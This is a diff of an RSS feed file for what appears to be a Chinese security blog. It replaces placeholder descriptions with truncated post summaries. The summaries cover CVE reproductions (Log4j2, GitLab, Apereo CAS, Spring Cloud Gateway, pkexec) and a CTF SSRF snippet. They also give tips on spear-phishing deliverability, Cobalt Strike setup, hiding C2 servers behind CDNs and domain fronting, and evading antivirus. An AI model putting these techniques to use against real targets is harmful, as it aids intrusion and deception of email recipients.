+        <description>zsh 的显示优化配置：随机经典语录 zsh的显示优化配置，我们自定义了一些「经典语录」，加入了zsh显示区域，这里实现的主要难点在于： 我们很容易把「经典语录」加入到数组里面，不过我们希望，在每次打开terminal时，都有一些惊喜的感受 ;) SHELL zsh --version zsh 5.7.1 (x86-apple-darwin19.0) TERMINAL SOFTWARE WARP v0.2026.03.18.08.24.stable_01 starship: starship --version 1.24.2 USAGE zshrc -&amp;gt; ~/.zshrc starsh…</description>
+        <pubDate>Fri, 09 Sep 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/daily/2022/Memroy-Of-Internet-FromCHN-Bybin4xin/</link>
-        <guid isPermaLink="true">/daily/2022/Memroy-Of-Internet-FromCHN-Bybin4xin/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/daily/2022/Memroy-Of-Internet-FromCHN-Bybin4xin/</guid>
         
         
         <category>daily</category>
         
       </item>
     
+      
       <item>
-        <title>about: Wangdingctf2022 Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/09/7
-        
-        </pubDate>
+        <title>about: 2022年网鼎杯玄武组-解题记录</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>零：WEB # 0x00 web237-openlitespeed SSRF &amp;lt;?php highlight_file(__FILE__); if (isset($_POST[&quot;curl_opt&quot;]) &amp;amp;&amp;amp; is_array($_POST[&quot;curl_opt&quot;])){ $ch = curl_init(); foreach ($_POST[&quot;curl_opt&quot;] as $key=&amp;gt;$value){ curl_setopt($ch, $key, $value); } $result = curl_exec($ch); curl_close($ch); echo $re…</description>
+        <pubDate>Wed, 07 Sep 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/WANGDINGCTF2022-Walkthrough/</link>
-        <guid isPermaLink="true">/about/WANGDINGCTF2022-Walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/WANGDINGCTF2022-Walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Apache Log4j2 Affect By Jdk Version Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/07/9
-        
-        </pubDate>
+        <title>about: Apache Log4J2 RCE JDK限制实验</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Apache Log4j-v2 RCE limit 对比表 JDK log4j-core/log4j-api setProperty RCE 8u181(&amp;lt;8u191) 2.14.0 ⭕(RMI/LDAP) ⭕(RMI/LDAP) 8u181(&amp;lt;8u191) 2.14.0 ❌(RMI/LDAP) ⭕(LDAP) 8u181(&amp;lt;8u191) 2.14.0 ❌(RMI/LDAP) ❌(RMI) 8u332(&amp;gt;8u191) 2.14.0 ⭕(RMI/LDAP) ⭕(RMI) 8u332(&amp;gt;8u191) 2.14.0 ⭕(RMI/LDAP) ❌(LDAP) 8u332(…</description>
+        <pubDate>Sat, 09 Jul 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Apache-log4j2-affect-By-JDK-version-walkthrough/</link>
-        <guid isPermaLink="true">/about/Apache-log4j2-affect-By-JDK-version-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Apache-log4j2-affect-By-JDK-version-walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Apereo Cas Lessthan 4 2 X Rce</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/06/6
-        
-        </pubDate>
+        <title>about: Apereo CAS &lt; 4.2.x 反序列化远程代码执行</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Apereo CAS &amp;lt; 4.2.x CAS靶场搭建 CAS::Maven仓库地址 cas-server-webapp::4.1.6 cas-server-webapp::4.2.7 分别进入下载Pom或者War，不想麻烦直接下载WAR包放到tomcat web文件夹就行。 如何发现CAS资产 Apereo Central Authentication Service版本 通过路由404报错查看版本：https://cas.example.com/cas/iwana404;) 在CAS访问404资源时跳转302，本地不管是否配置HTTPS证书都不会返回404页面，所以排除了HTTPS证…</description>
+        <pubDate>Mon, 06 Jun 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Apereo-CAS-Less-than-4-2-x-RCE/</link>
-        <guid isPermaLink="true">/about/Apereo-CAS-Less-than-4-2-x-RCE/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Apereo-CAS-Less-than-4-2-x-RCE/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Gitlab Rce With Snippet Function</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/05/18
-        
-        </pubDate>
+        <title>about: GitLab CVE-2021-22205 snippet RCE</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>复现 Create a new snippet 登录创建一个仓库，并且创建新的snippet In the description field, hit &quot;Attach a file&quot;; Select and uplaod echo_vakzz.jpg echo_vakzz.jpg上传附件 See that the file /tmp/vakzz has been created on the server 也可以通过未授权RCE，具体可以查看(CVE-2021-22205)RCE - 七、手工复现-未授权 制作rce图片可直接编辑，修改下面的代码就好；或者上面的文章中 [六、手工复现-有授…</description>
+        <pubDate>Wed, 18 May 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Gitlab-RCE-with-snippet-function/</link>
-        <guid isPermaLink="true">/about/Gitlab-RCE-with-snippet-function/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Gitlab-RCE-with-snippet-function/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Harpoon Strategy Attack Emailgateway Usage</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/05/17
-        
-        </pubDate>
+        <title>about: 鱼叉攻击策略落地：邮件网关应用</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>实现：如何尽可能快的落地邮件网关，并实现具有一定欺骗性的钓鱼邮件。 零、快速上场 我们这里使用的是SendCloud，注册进入后先后顺序： 添加域名DNS验证 如何在DNS平台上配置域名？ 创建API_USER并关联域名 得到apiuser及apikey 添加邮件模版 得到templateInvokeName 不过上面的SendCloud平台，免费方案至多只允许每天10封邮件，您可以查看更多解决方案点击查看这里 到此为止我们配置完成，上面有三个值需要我们记下，进入SendCloud DOC页面找到发送代码 doc/email_v2/code/代码示例 Python::模板发送 您也可以自行选…</description>
+        <pubDate>Tue, 17 May 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/2022-05-17-Harpoon-strategy-attack-EmailGateway-usage/</link>
-        <guid isPermaLink="true">/about/2022-05-17-Harpoon-strategy-attack-EmailGateway-usage/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/2022-05-17-Harpoon-strategy-attack-EmailGateway-usage/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Harpoon Strategy Attack From 0 To 1</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/05/16
-        
-        </pubDate>
+        <title>about: 鱼叉攻击策略落地：从零到一</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>邮件网关的选择 鱼叉攻击策略落地：邮件网关应用 钓鱼邮件的投递和伪造 提高送达成功率 适当控制发信的频率，如果短时间内向同一个邮箱地址发信，也会容易被标记为垃圾邮件。最好向同一邮箱发信间隔在2-5天 将较大的收件人列表分割成若干个小的，分时间段发送 使用变量，一般来说，邮件服务器多次收到来自同一个邮件IP地址的相同内容邮件，很容易就被判定为垃圾邮件。在进行邮件编辑时，多采用变量设置，像公司名、收件人，可以进行变量添加，避免邮件内容完全一致 载荷/Cobalt Stike Cobalt Stike备忘录 I: COBALT STIKE服务器搭建历程 Cobalt Stike备忘录 II: CO…</description>
+        <pubDate>Mon, 16 May 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Harpoon-strategy-attack-from-0-to-1/</link>
-        <guid isPermaLink="true">/about/Harpoon-strategy-attack-from-0-to-1/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Harpoon-strategy-attack-from-0-to-1/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Gitlab Cve 2020 10977 Rce</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/05/5
-        
-        </pubDate>
+        <title>about: GitLab CVE-2020-10977 任意文件读取漏洞导致的RCE</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>概述 GitLab 是一个用于仓库管理系统的开源项目，使用Git作为代码管理工具，并在此基础上搭建起来的web服务。 GitLab是由GitLabInc.开发 使用MIT许可证的基于网络的Git仓库管理工具，且具有wiki和issue跟踪功能。使用Git作为代码管理工具，并在此基础上搭建起来的web服务。 如何查看Gitlab Web版本 https://git-lab-domain.com/help 如果没有相关版本，那么需要先登录 如果您是运维人员，可以输入以下命令查看： $ cat /opt/gitlab/embedded/service/gitlab-rails/VERSION 零、…</description>
+        <pubDate>Thu, 05 May 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/GitLab-CVE-2020-10977-RCE/</link>
-        <guid isPermaLink="true">/about/GitLab-CVE-2020-10977-RCE/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/GitLab-CVE-2020-10977-RCE/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Gitlab Lfr Cve 2020 10977</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/04/29
-        
-        </pubDate>
+        <title>about: GitLab CVE-2020-10977 任意文件读取漏洞</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>概述 GitLab 是一个用于仓库管理系统的开源项目，使用Git作为代码管理工具，并在此基础上搭建起来的web服务。 GitLab是由GitLabInc.开发 使用MIT许可证的基于网络的Git仓库管理工具，且具有wiki和issue跟踪功能。使用Git作为代码管理工具，并在此基础上搭建起来的web服务。 如何查看Gitlab Web版本 https://git-lab-domain.com/help 如果没有相关版本，那么需要先登录 如果您是运维人员，可以输入以下命令查看： $ cat /opt/gitlab/embedded/service/gitlab-rails/VERSION 12…</description>
+        <pubDate>Fri, 29 Apr 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/GitLab-CVE-2020-10977/</link>
-        <guid isPermaLink="true">/about/GitLab-CVE-2020-10977/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/GitLab-CVE-2020-10977/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 未授权MongoDB：鸿门宴？</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/04/5
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>记一次自己菜鸟的模样 渗透中发现一个mongoDB的端口，尝试连上去后发现什么数据都读不到，诚惶诚恐，越往下越感觉和MysqlD Server伪造读取文件的现象接近，乃大恐； 战战兢兢 如履薄冰，无奈默默打开wireshark，重新连接一次数据库端口，记录之。 fake mysqlD 前置知识：《伪造mysql服务实现任意文件下载漏洞》 问题主要是出在LOAD DATA INFILE这个语法上，这个语法主要是用于读取一个文件的内容并且放到一个表中。 这两种用法的区别就是差了一个local，第一个 SQL 语句的意思是，读取服务器上/etc/passwd文件，并写入到TestTable中；第二…</description>
+        <pubDate>Tue, 05 Apr 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/mongoDB-unauth-pentest-walkthrough/</link>
-        <guid isPermaLink="true">/blog/2022/mongoDB-unauth-pentest-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/mongoDB-unauth-pentest-walkthrough/</guid>
         
         <category>笔记</category>
         
@@ -997,135 +993,135 @@
         
       </item>
     
+      
       <item>
-        <title>about: Cve 2022 22947 Spring Cloud Gateway Rce</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/03/15
-        
-        </pubDate>
+        <title>about: CVE-2022-22947 Spring-Cloud-Gateway-RCE</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>开源项目 Spring Cloud Gateway 的一个远程代码执行漏洞编号为 CVE-2022-22947 受影响的版本为： 3.1.0 3.0.0 到 3.0.6 旧的不受支持的版本也受影响 漏洞挖掘 靶场： java -jar spring-gateway-demo-0.0.1-SNAPSHOT.jar --debug . ____ _ __ _ _ /\\ / ___'_ __ _ _(_)_ __ __ _ \ \ \ \ ( ( )\___ | '_ | '_| | '_ \/ _` | \ \ \ \ \\/ ___)| |_)| | | | | || (_| | ) ) )…</description>
+        <pubDate>Tue, 15 Mar 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/CVE-2022-22947-Spring-Cloud-Gateway-RCE/</link>
-        <guid isPermaLink="true">/about/CVE-2022-22947-Spring-Cloud-Gateway-RCE/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/CVE-2022-22947-Spring-Cloud-Gateway-RCE/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Cobalt Stike Beacon Bypass Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/02/24
-        
-        </pubDate>
+        <title>about: CS上线木马免杀入门</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>木马上线老生常谈的问题就是免杀；特别是windows免杀，安全市场经过相当长一段时间的洗礼后，国内已然涌现出 很多「优秀」的安全软件； 所以本篇来简单聊一下免杀入门，如何快速针对自己的需求做出一个免杀效果还不错的木马； 注意/ATTENTION PLZ!!! Windows Defender关闭自动提交样本 Windows安全中心 -&amp;gt; 病毒和威胁防护 -&amp;gt; “病毒和威胁防护”设置 -&amp;gt; 管理设置 -&amp;gt; 自动提交样本【关】 过了免杀不要传到任何沙箱 1、环境 Golang Based on Windows Python Based on Window/Linux/ma…</description>
+        <pubDate>Thu, 24 Feb 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Cobalt-Strike-beacon-bypass-walkthrough/</link>
-        <guid isPermaLink="true">/about/Cobalt-Strike-beacon-bypass-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Cobalt-Strike-beacon-bypass-walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Cobalt Stike C2 Server Hidden</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/02/20
-        
-        </pubDate>
+        <title>about: 域名前置隐藏C2服务器</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>域名前置（Domain Fronting）隐藏C2服务器 在前文中我们已经通过CDN接入的方式实现了C2服务器IP的初步隐藏，但流量分析层面仍存在被溯源的风险。本文尝试使用域名前置（Domain Fronting）技术进一步隐藏C2通信流量，然而实践中发现国内主流云厂商已收紧CDN域名验证策略，记录踩坑过程以供后续参考。 1x00 什么是域名前置 域名前置（Domain Fronting）是一种基于HTTPS通信的域前置技术，核心原理是在TLS握手（SNI字段）和HTTP请求（Host头）中使用不同的域名： TLS ClientHello → SNI: legitimate.com (对CD…</description>
+        <pubDate>Sun, 20 Feb 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Cobalt-Strike-C2-domain-front-hidden/</link>
-        <guid isPermaLink="true">/about/Cobalt-Strike-C2-domain-front-hidden/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Cobalt-Strike-C2-domain-front-hidden/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Cobalt Stike Hidden True Ip</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/02/19
-        
-        </pubDate>
+        <title>about: Cobalt Strike服务器隐藏真实ip</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Cobalt Stike备忘录 II 本章阐述重点在于如何搭建针对C2服务器进行CDN接入以及真实ip隐藏 没写完，卡在CDN上线和CS密钥修改了，有空会继续补充完。 cobaltstrike服务端配置 TIPS: 查看Cobalt Stike服务器搭建 登录VPS启动teamserver 修改域名dns到Cloudflare 添加DNS A记录到teamserver监听的VPS 真实IP SSL/TLS - 边缘证书 - 确保如下选项为OFF： 自动 HTTPS 重写/始终使用 HTTPS 缓存 - 配置 - always online 等待完成ping域名后已经接入CDN； cobalt…</description>
+        <pubDate>Sat, 19 Feb 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Cobalt-Stike-hidden-true-ip/</link>
-        <guid isPermaLink="true">/about/Cobalt-Stike-hidden-true-ip/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Cobalt-Stike-hidden-true-ip/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Cobalt Stike Server Build Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/02/15
-        
-        </pubDate>
+        <title>about: Cobalt Strike服务器搭建历程</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Cobalt Stike备忘录 I 本章阐述重点在于如何搭建起一个C2服务器并且如何隐藏CS相关特征 搭建 #client scp Cobalt-Stike.tar.gz username@&amp;lt;vps_ip&amp;gt;:~ #server tar -zxvf Cobalt-Stike.tar.gz 0x01 no profile #server nohup ./teamserver &amp;lt;vps_ip&amp;gt; &amp;lt;connect_password&amp;gt; &amp;amp; #client java -XX:ParallelGCThreads=4 -XX:+AggressiveHeap -XX…</description>
+        <pubDate>Tue, 15 Feb 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Cobalt-Strike-Server-build-walkthrough/</link>
-        <guid isPermaLink="true">/about/Cobalt-Strike-Server-build-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Cobalt-Strike-Server-build-walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Cve 2021 4034 复现</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/02/9
-        
-        </pubDate>
+        <title>about: Polkit-CVE-2021-4034复现</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>2022-01-25，CVE-2021-4034利用详情发布。 该漏洞是Qualys研究团队在polkit的pkexec中发现的一个内存损坏漏洞，允许非特权用户获取root权限。 影响版本 不影响版本 复现环境 $ uname -a Linux ubuntu 5.8.0-55-generic #62~20.04.1-Ubuntu SMP Wed Jun 2 08:55:04 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux $ pkexec --version pkexec version 0.105 结果 EXP来源 /* * blasty-vs-pkexec…</description>
+        <pubDate>Wed, 09 Feb 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/polkit-CVE-2021-4034/</link>
-        <guid isPermaLink="true">/about/polkit-CVE-2021-4034/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/polkit-CVE-2021-4034/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Apache Log4j2 Rce Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/12/15
-        
-        </pubDate>
+        <title>about: Apache Log4J2 RCE复现历程</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Apache Log4j-v2.x-x RCE 影响版本： Apache Log4j 2.x &amp;lt;= 2.15.0-rc1 Apache Log4j 2.x &amp;lt; 2.15.0-rc1 RCE 环境准备 标题仓库中demo.jar(更接近实际渗透环境) 或者idea代码直接调试 Tips:2021-12-21更新： 原仓库作者已删除，我这里仓库重新上传了一份，apache-log4j-poc [apache-log4j-poc]-git:(main)&amp;gt;git remote -v origin https://github.com/tangxiaofeng7/apache-log…</description>
+        <pubDate>Wed, 15 Dec 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Apache-Log4j2-RCE-WalkThrough/</link>
-        <guid isPermaLink="true">/about/Apache-Log4j2-RCE-WalkThrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Apache-Log4j2-RCE-WalkThrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>daily: 随便写些</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/12/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>可能是病了吧，我是不愿去看的； 对着那张脸，胃里总不是滋味，像是要吐出来，但，我是不敢的，又怕上头来了批，说什么： “头翘得比天高，目中无人。” 索性就不去，辞了职。 想来其他人也如我这般得了病，只是在当胃开始翻江倒海时，他们心里却熄了火。 他们错了吗？ 没有；只是，他们是他，我是我，上级是上级，大抵如此。 心里不安，这却不像我，煞费苦心为了写封辞呈么；这让我些许烦躁，罢了，你就看到这罢！ 我打开手机一查，这手机日历竟没有假期。组长唧唧歪歪说着： “年轻人！多学一点”之类的话； 我横竖睡不着，仔细想了半夜，才从话音里听出来： 在空中歪歪斜斜飘着几个字：离职。</description>
+        <pubDate>Sat, 11 Dec 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/daily/2021/%E9%9A%8F%E4%BE%BF%E5%86%99%E4%BA%9B/</link>
-        <guid isPermaLink="true">/daily/2021/%E9%9A%8F%E4%BE%BF%E5%86%99%E4%BA%9B/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/daily/2021/%E9%9A%8F%E4%BE%BF%E5%86%99%E4%BA%9B/</guid>
         
         
         <category>daily</category>
         
       </item>
     
+      
       <item>
-        <title>blog: Frp Based On Golang</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/11/23
-        
-        </pubDate>
+        <title>blog: FRP Based On Golang</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>FRP Based On Golang frp 是一个专注于内网穿透的高性能的反向代理应用，支持 TCP、UDP、HTTP、HTTPS等多种协议。可以将内网服务以安全、便捷的方式通过具有公网 IP 节点的中转暴露到公网。 FRP 介绍 通过在具有公网 IP 的节点上部署 frp 服务端，可以轻松地将内网服务穿透到公网，同时提供诸多专业的功能特性，这包括： 客户端服务端通信支持 TCP、KCP 以及 Websocket 等多种协议。 采用 TCP 连接流式复用，在单个连接间承载更多请求，节省连接建立时间。 代理组间的负载均衡。 端口复用，多个服务通过同一个服务端端口暴露。 多个原生支持的客户端…</description>
+        <pubDate>Tue, 23 Nov 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/FRP-Based-On-Golang/</link>
-        <guid isPermaLink="true">/blog/2021/FRP-Based-On-Golang/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/FRP-Based-On-Golang/</guid>
         
         <category>Golang</category>
         
@@ -1138,30 +1134,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: Captcha Bypass Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/11/23
-        
-        </pubDate>
+        <title>about: BurpSuite验证码插件实验</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>开卷(juǎn) 可能是卷了吧，以前的我看到登录页面是不愿Intruder Attack的，心想：爆破这样的低效率工作，狗都不干； 现在看着页面上的验证码，心里总不是滋味，它似乎态度十分强硬：不准过！说着什么图灵测试、机器学习之类的胡话。 想来，其他人估计也跟我一样，不然网上的技术帖子怎么愈来愈多且高深了呢； 大抵这次，我们真的要站在巨人的肩膀上看这世界了吧？ 免费的验证码爆破接口，参上：smxiazi/NEW_xp_CAPTCHA $ git clone https://github.com/smxiazi/NEW_xp_CAPTCHA.git $ cd NEW_xp_CAPTCHA $ …</description>
+        <pubDate>Tue, 23 Nov 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/CAPTCHA-BYPASS-WALKTHROUGH/</link>
-        <guid isPermaLink="true">/about/CAPTCHA-BYPASS-WALKTHROUGH/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/CAPTCHA-BYPASS-WALKTHROUGH/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 用Github Actions有感</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/11/15
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>自律的代码 Github Actions Q：如何让我们在网络上（Github）看起来很勤快/自律？ A：使用Github Actions（滑稽） on: push: pull_request: schedule: # 换算为北京时间，加上八个小时 - cron: '0 16 * * 4' ## # - &quot;自律的5行代码&quot; ## Github Actions的简介 GitHub Actions 是 GitHub 的持续集成服务， 于2018年10月推出。 摘于GitHub Actions 入门教程 我更愿意把她叫做Paas(平台服务)；为什么？谈谈我最近这段时间使用的看法： 举一个简单的例子…</description>
+        <pubDate>Mon, 15 Nov 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/Feelings-with-using-Github-Action/</link>
-        <guid isPermaLink="true">/blog/2021/Feelings-with-using-Github-Action/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/Feelings-with-using-Github-Action/</guid>
         
         <category>笔记</category>
         
@@ -1172,30 +1168,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: Get Start En</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/11/7
-        
-        </pubDate>
+        <title>about: en</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Using Git To use Git on the command line, you will need to download, install, and configure Git on your computer. You can also install to use from the command line. For more information, see: “About.” If you want to work with Git locally, but do not want to use the command line, you can instead dow…</description>
+        <pubDate>Sun, 07 Nov 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/en/</link>
-        <guid isPermaLink="true">/about/en/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/en/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 备忘录</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/10/26
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>博客的自动化同步问题 当前重中之重在与对于博客的自动化同步问题的解决，那么自然需要对当下博客同步进行分析； 当下同步流程问题 B4xinSynchronize同步对应仓库 bin4xin.github.io =&amp;gt;git push&amp;gt; www.domain.com bin4xin.gitee.io =&amp;gt;git push&amp;gt; about.domain.com domain-www-cn =&amp;gt;scp&amp;gt; $vps/nginx_web/domain/www =&amp;gt;git-checkout&amp;gt; www.domain.com domain-about-cn =&amp;gt…</description>
+        <pubDate>Tue, 26 Oct 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/memorandum-todo/</link>
-        <guid isPermaLink="true">/blog/2021/memorandum-todo/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/memorandum-todo/</guid>
         
         <category>笔记</category>
         
@@ -1206,15 +1202,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 浅谈实际生产业务中公有云和私有云的边界</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/10/24
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
